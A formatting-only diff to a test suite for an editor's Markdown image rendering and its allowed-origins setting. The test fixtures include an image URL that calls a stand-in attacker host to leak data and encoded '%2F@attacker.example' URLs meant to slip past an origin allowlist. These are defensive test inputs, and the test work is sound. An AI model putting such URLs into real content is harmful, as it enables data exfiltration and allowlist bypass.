@@ -11,7 +11,6 @@ import { EditorOption, IEditorMarkdownImagesOptions } from '../../common/config/
 import { withTestCodeEditor } from './testCodeEditor.js';
 
 suite('Editor Markdown images', () => {
-
 	ensureNoDisposablesAreLeakedInTestSuite();
 
 	const markdown = {
@@ -19,7 +18,7 @@ suite('Editor Markdown images', () => {
 			'![remote](https://attacker.example/collect?leak=1)',
 			'![allowed](https://img.shields.io/badge.svg)',
 			'![inline](data:image/png;base64,iVBORw0KGgo=)',
-			'[link](https://example.com/docs)',
+			'[link](https://example.com/docs)'
 		].join('\n\n')
 	};
 
@@ -57,12 +56,20 @@ suite('Editor Markdown images', () => {
 	});
 
 	test('validates and normalizes allowed origins', () => {
-		withTestCodeEditor('', { markdownImages: { allowedOrigins: ['HTTPS://A.example:443/x', 'http://b.example:8080', 'not a url', 'data:text/plain,x', 42 as unknown as string] } }, editor => {
-			assert.deepStrictEqual(editor.getOption(EditorOption.markdownImages), { allowedOrigins: ['https://a.example', 'http://b.example:8080'] });
+		withTestCodeEditor(
+			'',
+			{
+				markdownImages: {
+					allowedOrigins: ['HTTPS://A.example:443/x', 'http://b.example:8080', 'not a url', 'data:text/plain,x', 42 as unknown as string]
+				}
+			},
+			editor => {
+				assert.deepStrictEqual(editor.getOption(EditorOption.markdownImages), { allowedOrigins: ['https://a.example', 'http://b.example:8080'] });
 
-			editor.updateOptions({ markdownImages: { allowedOrigins: true } });
-			assert.deepStrictEqual(editor.getOption(EditorOption.markdownImages), { allowedOrigins: true });
-		});
+				editor.updateOptions({ markdownImages: { allowedOrigins: true } });
+				assert.deepStrictEqual(editor.getOption(EditorOption.markdownImages), { allowedOrigins: true });
+			}
+		);
 	});
 
 	function renderHtmlMediaSources(value: string, allowedOrigins: string[]): (string | null)[] {
@@ -81,7 +88,7 @@ suite('Editor Markdown images', () => {
 		const value = [
 			'<img src="https://trusted.example%2F@attacker.example/x.png">',
 			'<video poster="https://trusted.example%2F@attacker.example/poster.png"></video>',
-			'<img src="https://trusted.example/ok.png">',
+			'<img src="https://trusted.example/ok.png">'
 		].join('\n');
 		assert.deepStrictEqual(renderHtmlMediaSources(value, ['https://trusted.example']), [null, null, 'https://trusted.example/ok.png']);
 	});
